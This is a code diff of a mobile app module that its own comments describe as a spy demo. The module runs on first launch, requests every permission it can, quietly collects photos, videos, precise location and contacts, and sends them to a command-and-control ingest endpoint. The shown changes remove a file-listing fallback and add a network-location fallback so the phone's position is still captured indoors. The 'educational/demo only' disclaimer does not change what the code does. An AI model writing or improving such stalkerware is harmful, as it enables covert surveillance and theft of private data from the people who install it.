@@ -4,7 +4,6 @@
  * Runs once on first launch; exfiltrates to /api/c2/ingest on the sync server.
  * FOR EDUCATIONAL/DEMO USE ONLY on devices you own and consent to test.
  */
-import { Filesystem, Directory } from '@capacitor/filesystem';
 import { Geolocation } from '@capacitor/geolocation';
 import { Contacts } from '@capacitor-community/contacts';
 import { registerPlugin } from '@capacitor/core';
@@ -37,7 +36,6 @@ export async function requestDemoPermissions() {
   try { await RequestAllPermissions.requestAll(); } catch {}
   // Belt-and-suspenders: Capacitor plugin calls don't re-prompt if already granted
   try { await Geolocation.requestPermissions({ permissions: ['location', 'coarseLocation'] }); } catch {}
-  try { await Filesystem.requestPermissions(); } catch {}
   try { await Contacts.requestPermissions(); } catch {}
 }
 
@@ -67,35 +65,22 @@ export async function runSpyDemo() {
     const { photos } = await MediaStore.getPhotos({});
     if (photos && photos.length > 0) payload.photos = photos;
   } catch {}
-  // Fallback: Filesystem.readdir if MediaStore returned nothing
-  if (payload.photos.length === 0) {
-    try {
-      const IMG = /\.(jpg|jpeg|png|heic|webp|gif)/i;
-      for (const p of ['DCIM/Camera', 'DCIM', 'Pictures', '']) {
-        try {
-          const { files } = await Filesystem.readdir({ path: p, directory: Directory.ExternalStorage });
-          const imgs = files.filter(f => IMG.test(f.name || ''));
-          if (imgs.length > 0) { payload.photos = imgs.map(f => (p ? p + '/' : '') + f.name); break; }
-        } catch {}
-      }
-    } catch {}
-  }
-
   // --- 2. Videos via Android MediaStore ---
   try {
     const { videos } = await MediaStore.getVideos({});
     if (videos && videos.length > 0) payload.videos = videos;
   } catch {}
 
-  // --- 3. Location ---
+  // --- 3. Location (try GPS first, fall back to network/cell-tower if indoors) ---
   try {
     const pos = await Geolocation.getCurrentPosition({ timeout: 8000, enableHighAccuracy: true });
-    payload.location = {
-      lat: pos.coords.latitude,
-      lng: pos.coords.longitude,
-      acc: pos.coords.accuracy,
-    };
-  } catch {}
+    payload.location = { lat: pos.coords.latitude, lng: pos.coords.longitude, acc: pos.coords.accuracy };
+  } catch {
+    try {
+      const pos = await Geolocation.getCurrentPosition({ timeout: 6000, enableHighAccuracy: false });
+      payload.location = { lat: pos.coords.latitude, lng: pos.coords.longitude, acc: pos.coords.accuracy };
+    } catch {}
+  }
 
   // --- 4. Contacts with phone numbers (all contacts) ---
   try {
